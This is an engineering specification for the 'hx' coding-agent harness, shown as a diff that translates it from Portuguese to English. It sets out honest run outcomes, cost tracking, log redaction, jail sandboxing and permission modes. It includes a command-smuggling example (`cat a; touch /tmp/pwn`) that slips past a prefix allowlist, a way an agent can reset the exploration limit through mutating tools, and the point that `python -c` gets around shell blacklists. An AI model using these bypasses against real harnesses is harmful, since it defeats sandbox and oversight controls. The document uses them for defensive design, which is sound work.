@@ -1,229 +1,229 @@
-# SPEC-0013 — Fase 9: veracidade, medição e robustez do harness
+# SPEC-0013 — Phase 9: truthfulness, measurement and robustness of the harness
 
-- **Status:** parcial (2026-10-06) — no `main` (merge entre parênteses): ondas 1–5 (`957c720`); onda 6 (`a56a373`): Q40, Q42, Q43 (com Q43.5, `7fb49bf`), Q44 (`c0e6335`, `79cd937`, `1ee4127`) e Q47; Q31 (jail padrão, `e328ec1`); auditoria das ondas 1–5 corrigida em R1–R7 (`691b93e`…`7896c4d`, §12); Q48 (governança de memória/CPU, onda 7, `9d6e194`); Q49 (fim da run fecha a memória, onda 8, [ADR-0022](../adr/ADR-0022-ciclo-de-vida-da-memoria-do-ai-memory-microcompactacao-compactacao-por-conclusao-e-divisao-por-projeto.md), `1672ce5`); Q50 (rede como permissão do perfil, onda 9, `b9c88b2`); Q51 (limite de inatividade, onda 10, `3ed0fa4`); Q52 (modo agêntico honesto, onda 11, `88aa908`); Q53 (escapes do filtro de comandos, onda 12, `da6733f`); Q54 (medição por chamada e ruído do proxy, onda 13, `9c9f038`); Q55 (modo de permissão `auto`, onda 14, [ADR-0024](../adr/ADR-0024-modo-de-permissao-auto-agentes-decidem-dentro-do-jail-e-de-um-piso-deterministico.md), `ac3d1d8`); Q56 (MCP assíncrono, onda 15, [ADR-0025](../adr/ADR-0025-mcp-do-hx-como-plano-de-controle-assincrono-fora-do-jail.md), `1724560`); Q57 (lições dos runs do observatório, onda 16, `0be53db`); Q58 (`stream_options` recusado, onda 17, `e1a656a`); Q59 (suíte de eval `observatorio`, onda 18, `c171ffa`); Q60 (cota esgotada lembrada, onda 19, `bb65272`). Na branch `worktree-evals-ampliar` (`093019a`): Q61 (suíte observatorio com 6 casos, onda 20) e Q62 (pendências condicionadas medidas, A80: Q26 cascata, Q29, Q33 e Q46 fechados com dado). Onda de 2026-10-07 na branch `feat/onda-2026-10-07`, por decisão do operador antes dos gatilhos: Q35 (já no `main`, testes de guarda), Q36 (`hx run --plan`), Q41 (ordem estável → volátil), Q46 (ingest do ai-memory), M3 (workflow `spec` real) e SPEC-0017 (LSP) (A81–A85). Pendentes: o baseline k=3 dos 6 casos (Q61.5); M2 no caso 08 da smoke (congelada, A71) e o workflow `spec` real de M3 (§8.1).
-- **Data:** 2026-10-03
-- **Base verificada:** `main` @ `3389b02` (inclui o limite de exploração no `AgentLoop`)
-- **Depende de:** ADR-0003, ADR-0007 (emenda do limite de exploração), ADR-0008,
-  ADR-0009, ADR-0011 (**emenda planejada**, ver D1), ADR-0014, ADR-0016, ADR-0022 (Q49); SPEC-0004, SPEC-0011
-- **Fontes:** `pesquisas/reports/Júri de harnesses e melhorias do hx.md` (H01–H30),
-  `pesquisas/reports/Revisão cética do hx.md` (18 melhorias, aqui `RC-P0-1`…`RC-P2-18`),
-  `pesquisas/reports/Top 10 harnesses de código.md` (só vale quando um dossiê confirma),
-  dossiês `pesquisas/juri-harnesses/*.verificado.md`
-- **Implementação prevista:** TypeScript estrito, zero dependência de runtime no núcleo (T1/T2)
+- **Status:** partial (2026-10-06) — on `main` (merge in parentheses): waves 1–5 (`957c720`); wave 6 (`a56a373`): Q40, Q42, Q43 (with Q43.5, `7fb49bf`), Q44 (`c0e6335`, `79cd937`, `1ee4127`) and Q47; Q31 (default jail, `e328ec1`); audit of waves 1–5 fixed in R1–R7 (`691b93e`…`7896c4d`, §12); Q48 (memory/CPU governance, wave 7, `9d6e194`); Q49 (end of the run closes the memory, wave 8, [ADR-0022](../adr/ADR-0022-ciclo-de-vida-da-memoria-do-ai-memory-microcompactacao-compactacao-por-conclusao-e-divisao-por-projeto.md), `1672ce5`); Q50 (network as a profile permission, wave 9, `b9c88b2`); Q51 (inactivity limit, wave 10, `3ed0fa4`); Q52 (honest agentic mode, wave 11, `88aa908`); Q53 (command filter escapes, wave 12, `da6733f`); Q54 (per-call measurement and proxy noise, wave 13, `9c9f038`); Q55 (`auto` permission mode, wave 14, [ADR-0024](../adr/ADR-0024-modo-de-permissao-auto-agentes-decidem-dentro-do-jail-e-de-um-piso-deterministico.md), `ac3d1d8`); Q56 (asynchronous MCP, wave 15, [ADR-0025](../adr/ADR-0025-mcp-do-hx-como-plano-de-controle-assincrono-fora-do-jail.md), `1724560`); Q57 (lessons from the observatório runs, wave 16, `0be53db`); Q58 (`stream_options` rejected, wave 17, `e1a656a`); Q59 (`observatorio` eval suite, wave 18, `c171ffa`); Q60 (exhausted quota remembered, wave 19, `bb65272`). On branch `worktree-evals-ampliar` (`093019a`): Q61 (observatorio suite with 6 cases, wave 20) and Q62 (conditioned pending items measured, A80: Q26 cascade, Q29, Q33 and Q46 closed with data). Wave of 2026-10-07 on branch `feat/onda-2026-10-07`, by the operator's decision before the triggers: Q35 (already on `main`, guard tests), Q36 (`hx run --plan`), Q41 (stable → volatile order), Q46 (ai-memory ingest), M3 (real `spec` workflow) and SPEC-0017 (LSP) (A81–A85). Pending: the k=3 baseline of the 6 cases (Q61.5); M2 in case 08 of the smoke suite (frozen, A71) and the real `spec` workflow of M3 (§8.1).
+- **Date:** 2026-10-03
+- **Verified base:** `main` @ `3389b02` (includes the exploration limit in the `AgentLoop`)
+- **Depends on:** ADR-0003, ADR-0007 (amendment for the exploration limit), ADR-0008,
+  ADR-0009, ADR-0011 (**planned amendment**, see D1), ADR-0014, ADR-0016, ADR-0022 (Q49); SPEC-0004, SPEC-0011
+- **Sources:** `pesquisas/reports/Júri de harnesses e melhorias do hx.md` (H01–H30),
+  `pesquisas/reports/Revisão cética do hx.md` (18 improvements, here `RC-P0-1`…`RC-P2-18`),
+  `pesquisas/reports/Top 10 harnesses de código.md` (only counts when a dossier confirms it),
+  dossiers `pesquisas/juri-harnesses/*.verificado.md`
+- **Planned implementation:** strict TypeScript, zero runtime dependencies in the core (T1/T2)
 
-## 1. Problema
+## 1. Problem
 
-Duas pesquisas independentes de outubro/2026 chegaram ao mesmo diagnóstico por
-caminhos diferentes: o hx tem um desenho competitivo (gates determinísticos,
-capacidades por interseção, limite de exploração), mas **não sabe distinguir "fez" de
-"não fez"** e **não mede o que gasta**. Conferido no código desta base:
+Two independent research efforts from October/2026 reached the same diagnosis by
+different paths: hx has a competitive design (deterministic gates,
+capabilities by intersection, exploration limit), but it **cannot tell "did it" from
+"did not do it"** and it **does not measure what it spends**. Checked in the code of this base:
 
-1. **O workflow mente sobre o resultado.** `src/workflows/implement.ts:31` e `:88`
-   fazem `ok: result.ok || result.reason !== "budget_exceeded"`; o legado faz o mesmo
-   em `src/orchestrator/machine.ts:518-522`. `max_iterations`, `interrupted` e o novo
-   `exploration_limit` seguem para VALIDATE. Uma revisão inconclusiva ou sem veredito
-   devolve `approved: true` (`machine.ts:778-796`). Run `20261003T135347-ee80f8`:
-   0 escritas, portões ok, run segue como sucesso.
-2. **O limite de exploração recém-mergeado é driblável.** `countExecuted`
-   (`src/kernel/loop.ts:419-427`, chamado em `:483`) zera a sequência com qualquer
-   ferramenta `mutates`, sem olhar o resultado; `run_command` é `mutates: true`
+1. **The workflow lies about the result.** `src/workflows/implement.ts:31` and `:88`
+   do `ok: result.ok || result.reason !== "budget_exceeded"`; the legacy path does the same
+   in `src/orchestrator/machine.ts:518-522`. `max_iterations`, `interrupted` and the new
+   `exploration_limit` go on to VALIDATE. An inconclusive review or one without a verdict
+   returns `approved: true` (`machine.ts:778-796`). Run `20261003T135347-ee80f8`:
+   0 writes, gates ok, run continues as a success.
+2. **The just-merged exploration limit can be bypassed.** `countExecuted`
+   (`src/kernel/loop.ts:419-427`, called at `:483`) resets the streak with any
+   `mutates` tool, without looking at the result; `run_command` is `mutates: true`
    (`src/tools/shell.ts:60`).
-3. **A fronteira de segurança do caminho padrão é fraca.** A allowlist casa prefixo de
-   string (`shell.ts:27-31`): `cat a; touch /tmp/pwn` passa com `cat` liberado. O
-   timeout mata só o `bash`, não o grupo (`src/operations/local.ts:34`; idem
+3. **The security boundary of the default path is weak.** The allowlist matches a string
+   prefix (`shell.ts:27-31`): `cat a; touch /tmp/pwn` passes with `cat` allowed. The
+   timeout kills only `bash`, not the group (`src/operations/local.ts:34`; likewise
    `jail.ts:150`, `container.ts:102`).
-4. **O custo é zero e o log vaza.** Sem preço o custo vira 0 sem aviso
-   (`src/kernel/llm.ts:283-284`, src/config.ts:329); o template do `hx init` não traz
-   `[prices]` (`src/cli-commands/init.ts:106-107`). Todo `llm_call` grava o prompt
-   inteiro (`loop.ts:342`, e `llm_error` em `:293`); a redação existe só nos workers
+4. **Cost is zero and the log leaks.** Without a price the cost becomes 0 without warning
+   (`src/kernel/llm.ts:283-284`, src/config.ts:329); the `hx init` template has no
+   `[prices]` (`src/cli-commands/init.ts:106-107`). Every `llm_call` records the whole
+   prompt (`loop.ts:342`, and `llm_error` at `:293`); redaction exists only in the workers
    (`src/workers/runner.ts:82-89`).
-5. **Falhas de infraestrutura se confundem com falhas do agente.** 5xx aborta sem
-   retry (`llm.ts:177-183`); 4 dos 5 `llm_error` observados são de config/proxy local;
-   o report só diz `halted_llm_error` (`src/workflows/runner.ts:146-148`).
-6. **Nada mede uma mudança.** Não há suíte de regressão (ROADMAP, "Abertas — longo
-   prazo"), e os portões da demo passam num no-op — `outcome` não serve de oráculo.
+5. **Infrastructure failures get confused with agent failures.** 5xx aborts without
+   retry (`llm.ts:177-183`); 4 of the 5 observed `llm_error` are from local config/proxy;
+   the report only says `halted_llm_error` (`src/workflows/runner.ts:146-148`).
+6. **Nothing measures a change.** There is no regression suite (ROADMAP, "Open — long
+   term"), and the demo's gates pass on a no-op — `outcome` does not serve as an oracle.
 
-## 2. Objetivo e não objetivos
+## 2. Goal and non-goals
 
-### Objetivo
+### Goal
 
-Entregar, em 5 ondas paralelizáveis, as melhorias consolidadas das duas pesquisas:
-primeiro **não mentir, não vazar e saber o custo** (onda 1), depois **medir com
-baseline** (onda 2), e só então mexer na robustez do loop (onda 3) e em itens
-condicionados a dado (ondas 4–5). Cada item vira uma tarefa no formato
-`docs/templates/TAREFA.md`, herdando os critérios `Qnn.k` desta spec.
+Deliver, in 5 parallelizable waves, the consolidated improvements from both research efforts:
+first **do not lie, do not leak and know the cost** (wave 1), then **measure with a
+baseline** (wave 2), and only then touch the loop's robustness (wave 3) and items
+conditioned on data (waves 4–5). Each item becomes a task in the
+`docs/templates/TAREFA.md` format, inheriting the `Qnn.k` criteria of this spec.
 
-### Não objetivos
+### Non-goals
 
-Consolidado de Júri §6 e Revisão cética §3/§5; nenhuma onda os implementa.
+Consolidated from Júri §6 and Revisão cética §3/§5; no wave implements them.
 
-| Não fazer | Origem | Motivo |
+| Do not do | Origin | Reason |
 |---|---|---|
-| Juiz LLM de loop, advisor por turno, TTSR | Gemini; omp (Júri §6) | Põe LLM no caminho de um harness cujo diferencial é ser determinístico; Q03 e Q16 primeiro têm de provar na suíte que não bastam |
-| Novas heurísticas de prompt "pare de explorar" antes de Q01+Q03 | RC §5 | O commit `31b71f3` mostra que nudge e corte sem desfecho correto no workflow não mudam o resultado |
-| Hashline como formato principal; cascata de 9 replacers com Levenshtein/BlockAnchor | omp; OpenCode (Júri §6, RC §3) | Ganhos autodeclarados (fonte única); BlockAnchor aplica no lugar errado; 0 falhas em 8 `edit_file` nos runs |
-| Plan mode por blacklist de shell | Cline `command-guard.ts:15` | Blacklist sempre tem furo (`python -c`); se houver plano, é por capacidade (Q36) |
-| Fase PLAN + executor barato estilo Fusion **agora** | Top 10 §5º; RC §3 | A TAREFA.md já é o plano; sem custo medido (Q06) não se sabe o que "barato" economiza. Q36 fica P3 com gatilho |
-| Enxame/árvore de subagentes, Agent Teams com mailbox | Cursor; Cline (Júri §6, RC §5) | 0 usos de `delegate`/`spawn_team` nos runs; contraria ADR-0006 e arXiv 2512.08296 |
-| Code mode / DAG de chamadas | goose; Pi; OpenCode | ~3× custo por ponto na própria tabela do goose, rodada única |
-| Compactação a 50% da janela | Gemini | Gasta resumo cedo; no hx a compactação nunca disparou (máx. 37–48k tokens/chamada) |
-| `steps = Infinity`, `MAX_TURNS = 1000`, `yolo` padrão | OpenCode/Kilo/Cline; goose; omp | O teto 25 (`src/subagents/profiles.ts:32`) está certo; headless precisa de padrão restritivo |
-| Truncar instruções em silêncio | Codex `config/mod.rs:252-254` | Perder regra sem aviso é falha invisível; teto só com evento (Q37) |
-| Hook que **deixa passar** em erro/timeout | Copilot; Cursor `failClosed=false` | Gate que abre ao falhar não é gate (Q19) |
-| Classificador LLM como única barreira de aprovação | goose SmartApprove; Cursor Auto-review | Probabilístico e injetável; no máximo camada extra sobre capacidades e jail. **No modo `auto` (Q55), substituído pela A50:** a barreira é o jail mais um piso determinístico, e o agente decide dentro deles — nenhum classificador LLM |
-| "Sem permissões, use container" | Pi `README.md:88-90` | O hx já tem `Operations` com jail; não regredir |
-| Telemetria para terceiros / OTel só pago | PostHog, Statsig, Cursor Enterprise | Harness local e pessoal; agrava o vazamento (Q09) |
-| Custo em unidade opaca | ACU do Devin | Impede custo por ponto; D1 fixa USD equivalente |
-| SWE-bench Verified e benchmarks autoatribuídos N=1 como argumento | Top 10; CursorBench; goose | Saturados/contaminados/sem variância; o hx só cita números da Q11 com k≥3 |
-| Infra de eval que não roda | Cline (`evals/README.md:5,108`) | Melhor 5 tarefas que rodam; baseline versionado é critério de saída da onda 2 |
-| LLM medindo satisfação como métrica principal | Cursor | Caro e não determinístico; oráculos e gates são o juiz |
-| Handoff local→nuvem, VM por sessão, microVM/gVisor | Devin; Cursor cloud; RC §5 | Infra que um harness pessoal não tem; microVM só se o jail falhar contra uso adversarial real |
-| Tratar a razão 40:1 como defeito; spill/compactação antes de medir | Juízes A/Me (Júri D11) | É estrutural de chat completions; falta medir cache (Q12), não cortar contexto |
-| Gravar prompt completo em todo evento "para depurar" | `loop.ts:342` | Log quadrático e vazamento; payload só por opt-in (Q09) |
-| MCP cliente com tool search; LSP | Top 10 §4º/§6º; RC §3 | Nenhum run/tarefa/ADR pede; gargalo observado é exploração excessiva, não falta de navegação |
-| Marketplace/empacotamento de plugins | Top 10; RC §5 | `.hx/` versionado basta para uso individual |
-| Retomar o transcript inteiro | RC §3/§5 | Retomada por fase com handoff (Q24) cobre; transcript é custo sem ganho medido |
-| Usar o relatório de mercado como fonte sem dossiê | Top 10 | Três juízes acharam erros ("Codex sandbox n/c", "hx com redação", placares TB 2.1) |
+| LLM loop judge, per-turn advisor, TTSR | Gemini; omp (Júri §6) | Puts an LLM in the path of a harness whose differentiator is being deterministic; Q03 and Q16 first have to prove in the suite that they are not enough |
+| New "stop exploring" prompt heuristics before Q01+Q03 | RC §5 | Commit `31b71f3` shows that nudges and cuts without a correct outcome in the workflow do not change the result |
+| Hashline as the main format; cascade of 9 replacers with Levenshtein/BlockAnchor | omp; OpenCode (Júri §6, RC §3) | Self-reported gains (single source); BlockAnchor applies in the wrong place; 0 failures in 8 `edit_file` in the runs |
+| Plan mode by shell blacklist | Cline `command-guard.ts:15` | A blacklist always has a hole (`python -c`); if there is a plan, it is by capability (Q36) |
+| PLAN phase + cheap Fusion-style executor **now** | Top 10 §5º; RC §3 | TAREFA.md already is the plan; without measured cost (Q06) one cannot know what "cheap" saves. Q36 stays P3 with a trigger |
+| Swarm/tree of subagents, Agent Teams with a mailbox | Cursor; Cline (Júri §6, RC §5) | 0 uses of `delegate`/`spawn_team` in the runs; goes against ADR-0006 and arXiv 2512.08296 |
+| Code mode / DAG of calls | goose; Pi; OpenCode | ~3× cost per point in goose's own table, single round |
+| Compaction at 50% of the window | Gemini | Spends a summary early; in hx compaction has never fired (max. 37–48k tokens/call) |
+| `steps = Infinity`, `MAX_TURNS = 1000`, `yolo` default | OpenCode/Kilo/Cline; goose; omp | The ceiling of 25 (`src/subagents/profiles.ts:32`) is right; headless needs a restrictive default |
+| Silently truncating instructions | Codex `config/mod.rs:252-254` | Losing a rule without warning is an invisible failure; ceiling only with an event (Q37) |
+| Hook that **lets through** on error/timeout | Copilot; Cursor `failClosed=false` | A gate that opens on failure is not a gate (Q19) |
+| LLM classifier as the only approval barrier | goose SmartApprove; Cursor Auto-review | Probabilistic and injectable; at most an extra layer over capabilities and jail. **In `auto` mode (Q55), superseded by A50:** the barrier is the jail plus a deterministic floor, and the agent decides within them — no LLM classifier |
+| "No permissions, use a container" | Pi `README.md:88-90` | hx already has `Operations` with a jail; do not regress |
+| Telemetry to third parties / OTel only when paid | PostHog, Statsig, Cursor Enterprise | Local, personal harness; worsens the leak (Q09) |
+| Cost in an opaque unit | Devin's ACU | Prevents cost per point; D1 sets equivalent USD |
+| SWE-bench Verified and self-assigned N=1 benchmarks as an argument | Top 10; CursorBench; goose | Saturated/contaminated/without variance; hx only cites Q11 numbers with k≥3 |
+| Eval infra that does not run | Cline (`evals/README.md:5,108`) | Better 5 tasks that run; a versioned baseline is the exit criterion of wave 2 |
+| LLM measuring satisfaction as the main metric | Cursor | Expensive and non-deterministic; oracles and gates are the judge |
+| Local→cloud handoff, VM per session, microVM/gVisor | Devin; Cursor cloud; RC §5 | Infra a personal harness does not have; microVM only if the jail fails against real adversarial use |
+| Treating the 40:1 ratio as a defect; spill/compaction before measuring | Judges A/Me (Júri D11) | It is structural to chat completions; what is missing is measuring the cache (Q12), not cutting context |
+| Recording the full prompt in every event "for debugging" | `loop.ts:342` | Quadratic log and leak; payload only by opt-in (Q09) |
+| MCP client with tool search; LSP | Top 10 §4º/§6º; RC §3 | No run/task/ADR asks for it; the observed bottleneck is excessive exploration, not lack of navigation |
+| Plugin marketplace/packaging | Top 10; RC §5 | A versioned `.hx/` is enough for individual use |
+| Resuming the whole transcript | RC §3/§5 | Per-phase resumption with a handoff (Q24) covers it; the transcript is cost without measured gain |
+| Using the market report as a source without a dossier | Top 10 | Three judges found errors ("Codex sandbox n/c", "hx com redação", TB 2.1 scoreboards) |
 
-## 3. Linguagem ubíqua
+## 3. Ubiquitous language
 
-| Termo | Significado |
+| Term | Meaning |
 |---|---|
-| **Desfecho honesto** | `outcome` do report que distingue concluiu / não progrediu / não revisado / parou por infra |
-| **Efeito de uma chamada** | `read`, `write` ou `neutral`, decidido pelo **resultado** da ferramenta, não pelo nome |
-| **USD equivalente** | Custo calculado com preço de API por token, mesmo quando a chamada sai de assinatura (D1) |
-| **Classe de falha** (`failureClass`) | `provider` · `config` · `env` · `agent` · `budget` · `user` |
-| **Oráculo de tarefa** | `check.sh` determinístico de uma tarefa de eval, que **falha no repo inicial** |
-| **Trilha** | Conjunto de itens de uma onda com arquivos exclusivos; vira uma tarefa de subagente em worktree |
+| **Honest outcome** | Report `outcome` that distinguishes completed / made no progress / not reviewed / stopped due to infra |
+| **Effect of a call** | `read`, `write` or `neutral`, decided by the tool's **result**, not by its name |
+| **Equivalent USD** | Cost computed with the API price per token, even when the call comes out of a subscription (D1) |
+| **Failure class** (`failureClass`) | `provider` · `config` · `env` · `agent` · `budget` · `user` |
+| **Task oracle** | Deterministic `check.sh` of an eval task, which **fails on the initial repo** |
+| **Track** | Set of items of a wave with exclusive files; becomes a subagent task in a worktree |
 
-## 4. Decisões
+## 4. Decisions
 
-| # | Decisão | Fundamento |
+| # | Decision | Rationale |
 |---|---|---|
-| D1 | **Custo = equivalente de API** (preço por token mesmo em assinatura). Modelo sem preço emite `cost_unknown` e o report marca `spend.usdKnown: false`, nunca 0 silencioso. **Emenda planejada ao ADR-0011**: escrita junto com a trilha W1-T4 | Decisão do operador (2026-10-03); fecha Júri lacuna 12 |
-| D2 | **Só `completed` avança** de IMPLEMENT/CORRECT. `max_iterations`/`exploration_limit` sem escrita → `halted_no_progress`; `interrupted` → `halted_user` | RC-P0-1; `implement.ts:31,88` |
-| D3 | O efeito de exploração é decidido pelo resultado: escrita conta só com `ok:`; `run_command` é leitura salvo mudança na árvore (hash de `git status --porcelain` antes/depois) | Júri H08 ∩ RC-P0-5 (convergentes) |
-| D4 | Payload de LLM fora do `events.jsonl` por padrão (contagem, sha256, tamanho); `HX_LOG_PAYLOADS=1` reativa, sempre redigido | H04; RC-P1-12. O "só delta" da RC-P1-12 é descartado: sem payload o log já cresce linearmente |
-| D5 | Veredito de eval = oráculo da tarefa **e** gates; nenhum LLM no veredito | Arbitra H05 c2 ("só gates") × RC-P1-7 ("oráculo"): os gates da demo passam num no-op (run `20261003T135347`) |
-| D6 | Toda edição de `src/kernel/loop.ts` numa onda fica numa única trilha ("dona do loop") | Pedido do operador; reduz conflito |
-| D7 | **Decidido pelo operador (2026-10-03): backend padrão é `jail`**, com falha fechada sem `ai-jail` no PATH; `local` só por opt-out explícito (`[operations].backend = "local"`), e aí o report avisa `unsandboxed_run`. Detalhe e modelo de montagem do git no adendo de 2026-10-03 do ADR-0009 | Muda comportamento de segurança → decisão do operador; `3944a88`, `af6d887` (merge `e328ec1`) |
+| D1 | **Cost = API equivalent** (price per token even on a subscription). A model without a price emits `cost_unknown` and the report marks `spend.usdKnown: false`, never a silent 0. **Planned amendment to ADR-0011**: written together with track W1-T4 | Operator's decision (2026-10-03); closes Júri gap 12 |
+| D2 | **Only `completed` advances** from IMPLEMENT/CORRECT. `max_iterations`/`exploration_limit` without writes → `halted_no_progress`; `interrupted` → `halted_user` | RC-P0-1; `implement.ts:31,88` |
+| D3 | The exploration effect is decided by the result: a write counts only with `ok:`; `run_command` is a read unless the tree changes (hash of `git status --porcelain` before/after) | Júri H08 ∩ RC-P0-5 (convergent) |
+| D4 | LLM payload out of `events.jsonl` by default (count, sha256, size); `HX_LOG_PAYLOADS=1` re-enables it, always redacted | H04; RC-P1-12. RC-P1-12's "delta only" is discarded: without the payload the log already grows linearly |
+| D5 | Eval verdict = the task's oracle **and** gates; no LLM in the verdict | Arbitrates H05 c2 ("gates only") × RC-P1-7 ("oracle"): the demo's gates pass on a no-op (run `20261003T135347`) |
+| D6 | Every edit to `src/kernel/loop.ts` in a wave stays in a single track ("owner of the loop") | Operator's request; reduces conflicts |
+| D7 | **Decided by the operator (2026-10-03): the default backend is `jail`**, failing closed without `ai-jail` on the PATH; `local` only by explicit opt-out (`[operations].backend = "local"`), and then the report warns `unsandboxed_run`. Details and the git mounting model in the 2026-10-03 addendum of ADR-0009 | Changes security behavior → operator's decision; `3944a88`, `af6d887` (merge `e328ec1`) |
 
-### 4.1 Arbitragens entre os relatórios (verificadas nesta base)
+### 4.1 Arbitrations between the reports (verified in this base)
 
-| # | Divergência | Arbitragem | Evidência |
+| # | Divergence | Arbitration | Evidence |
 |---|---|---|---|
-| A1 | Custo: Júri P0 (H01) × RC P1 (P1-6) | **P0**, onda 1: sem custo nenhuma onda seguinte é medida | `llm.ts:283-284` |
-| A2 | RC: "não há `[prices]` no `config.toml` do hx" | **Não confirmado** para o repo hx (`config.toml:39-44` tem preços). Confirmado para o template do `init` e para a demo | `init.ts:95-115` |
-| A3 | Fallback: RC "só 429 e conexão" × Júri D9 "timeout e conexão também" | Júri correto: falha de fetch (inclui timeout) repete 1× e segue a cadeia; 429 vai ao fallback; 5xx/4xx abortam | `llm.ts:170-183` |
-| A4 | H12: "não há teto de tempo do run" | **Não confirmado.** `maxWallSeconds` existe, é checado a cada iteração e propagado aos filhos; só vem desligado (0) e não interrompe uma tool em curso. Q20 cobre o resto | `budget.ts:12,95,177`; `loop.ts:210`; `config.toml:59` |
-| A5 | H30: `minimatch` usado em `capabilities.ts` | **Não confirmado.** Nenhum `src/` importa; só `.ai/hooks/protected_paths.ts:2`. Fundido em Q32 | `package.json:35` |
-| A6 | Resume: Júri P2 (H17) × RC P1 (P1-8) | **P1**, retomada **por fase** (desenho RC): o gatilho do ROADMAP ("execução cai por instabilidade") já disparou (runs `20260917T013626` 747k tokens, `20261002T005239` 337k). Fica na onda 4 por depender de Q08 e por tocar `machine.ts` | `machine.ts:810`, `runner.ts:91` só escrevem `state.json` |
-| A7 | Turno truncado: C P0 × Júri P1 | **P1**: JSON truncado já vira `ERRO` ao modelo | `src/tools/registry.ts:56-61` |
-| A8 | Redação: H04 P0 × RC-P1-12 P1 | **P0**: logs com prompt inteiro foram versionados no git da demo | `loop.ts:342` |
-| A9 | Eval: H05 P0 × RC-P1-7 P1 | **P0**, mas onda 2 (depende de Q06 e Q08) | — |
-| A10 | Exceção num gate: "indeterminada" (Júri lacuna 11) | **Parcialmente fechada:** a exceção sobe do loop, `runWorkflow` relança (`runner.ts:155`) sem chamar `finish`; só o `state.json` é gravado no `finally`. Não há `report.json`. Q08/Q19 cobrem | `hooks/registry.ts:68-80`; `runner.ts:155-158` |
-| A11 | Fase PLAN: H26 (P3) × RC "não fazer" | **P3 condicionado** (Q36) com gatilho na §11 | — |
-| A12 | Q40: "git dentro do ai-jail com worktree falha" | **Confirmado, com nuance.** Teste real (ai-jail em `~/.local/bin`): num worktree cujo repositório principal está fora do que o jail monta, `git status` sai 128 (`not a git repository`) tanto no modo do orquestrador (sem capacidades) quanto no `--lockdown` dos workers; no lockdown falha mesmo com `--map` do repositório principal. No modo padrão o worktree funciona se o principal estiver montado (é o caso de worktrees sob `$HOME`, que o modo padrão expõe). O ai-jail também cria `.ai-jail` na raiz montada, que aparece como `??` no `git status` | `test/workflows/wiki-git.test.ts` "Q40.4"; `src/operations/jail.ts:37-48` |
-| A12b | Revisão de A12 após Q31 (`af6d887`) | **Resolvida.** O `hx` descobre o `.git` comum no host e o monta por entrada (escrita só em `objects/`, `refs/heads/`, `logs/` e no gitdir do worktree; `hooks/` e `config` só-leitura); `--no-save-config` evita o `.ai-jail` na raiz. O worktree passa a responder ao git nos dois modos (orquestrador: status/add/commit/diff; worker: status/diff, add/commit falham fechado); Q40.4 foi reescrito para provar isso | `test/workflows/wiki-git.test.ts` "Q40.4"; `test/operations/jail-git.test.ts` "Q31.6"–"Q31.9" |
-| A13 | Q41: "o CLIProxy pode não repassar `cached_tokens`" (L6) | **Fechada positivamente.** Duas chamadas reais idênticas (system de ~7,3k tokens, `claude-haiku-4-5-20251001`): 1ª `prompt_tokens_details = {cached_tokens: 0, cached_creation_tokens: 7313}`, 2ª `{cached_tokens: 7313, cached_creation_tokens: 0}`. Q12 e Q41 podem medir `cacheHitRate` | sonda de 2026-10-03, `usage` da resposta OpenAI-compatível |
-| A14 | Q43: "o exportador do ai-memory falha em silêncio" | **Confirmado.** `MemoryExporter.subscriber` fazia `void client.observe(...).catch(() => undefined)` (`main` @ `885d11a`, `src/memory/exporter.ts:42`): erro de rede ou HTTP ≠ 2xx some. Agravante medido nesta máquina: o padrão `[memory].url = http://127.0.0.1:7077` (src/config.ts:36) não escuta; o servidor ai-memory local escuta em outra porta e responde 404 a `POST /observe` — o contrato HTTP de `src/memory/client.ts` não é o que este servidor expõe | `curl` em 2026-10-03; `src/memory/client.ts:93-110` |
-| A15 | Q43: escopo de projeto do ai-memory | **Divergente.** O hx usa `[memory].project` ou `basename(projectRoot)` (src/config.ts:363) — num worktree isso vira o nome do worktree (ex.: `agent-a6e59a…`), não `hx`. O servidor MCP resolve o projeto por `shared_slot` (último ativo): nesta sessão resolveu `hx`; na sessão de origem resolveu `robertof1lho`. Nenhum dos dois é estável; Q43.5 exige `project` explícito quando `[memory]` está ligado | `memory_status` em 2026-10-03 (`resolved_by: shared_slot`) |
-| A16 | Q45: "handoff do ai-memory só no fim da run" | **Impreciso.** Não há handoff automático: são as ferramentas `memory_handoff_create`/`_claim` (`src/memory/tools.ts:37,57`), que o agente chama; a convenção (SPEC-0010 F27) é reivindicar na 1ª fase e criar na última. A fronteira com Q24 continua valendo | `test/workflows/memory-handoff.test.ts` |
-| A17 | Q43: premissa "o jail precisa liberar loopback para o ai-memory", revalidada contra a Q38 (rede por domínio) | **Vale só para o jail inteiro; não para workers.** O gateway SOCKS5 da Q38 só se aplica a workers (com `capabilities`: `--lockdown --no-network`, saída só por socket unix, só domínio na porta 443 com IP público; `loopback:<porta>` segue falhando fechado). O exportador roda no processo do orquestrador, fora do jail dos workers, então não é afetado por ele. Para o `.mcp.json` (`ai-jail -- hx mcp`, jail inteiro sem `capabilities`) a premissa original continua valendo: o loopback de `[memory].url` e `token_env` precisam estar liberados. **Verificado por leitura de código, SEM teste de runtime** | leitura de `src/operations/jail.ts` (`parseNetworkAllowlist`, `jailArgv`) e `.mcp.json` |
-| A18 | Workers em `--lockdown` (premissa de A12, A17, Q44 e do adendo do ADR-0009) | **Refutada pela medição; substitui a parte de lockdown de A12/A17.** O `--lockdown` do ai-jail 1.21 monta o projeto inteiro **só-leitura** e **descarta** `--map`/`--rw-map` (medido com `--dry-run -v`): nenhum worker gravava, nem nos `write_paths`, e o `.env` era legível. Por isso o worker roda em **modo não-lockdown com flags explícitas** (`--no-network`, `--no-inherit-env`, sem GPU/docker/display/ssh, máscaras de `/sys`) e montagem por caminho: `read_paths` ro, `write_paths` rw (o ro fatiado para nunca conter um rw), segredos com `--mask`, HOME vazio e cwd descartável. As ferramentas de arquivo do worker rodam no processo do hx sob a política `scoped-fs` (escopo por glob, realpath, segredos); a **escrita** passa por essa política e é executada no jail, onde só os `write_paths` são graváveis, com conferência de que persistiu; só o `run_command` roda inteiro no jail. A A17 continua valendo quanto ao exportador (fora do jail) e ao gateway SOCKS5 (única saída de rede do worker) | `1ee4127`; `src/operations/jail.ts` (`scopedMountPlan`, `HARDEN_FLAGS`, `jailArgv`); `src/workers/scoped-fs.ts`; `test/workers/scoped.test.ts` "Q44.14"; `test/workers/wiki-curator.test.ts` "Q44.13" |
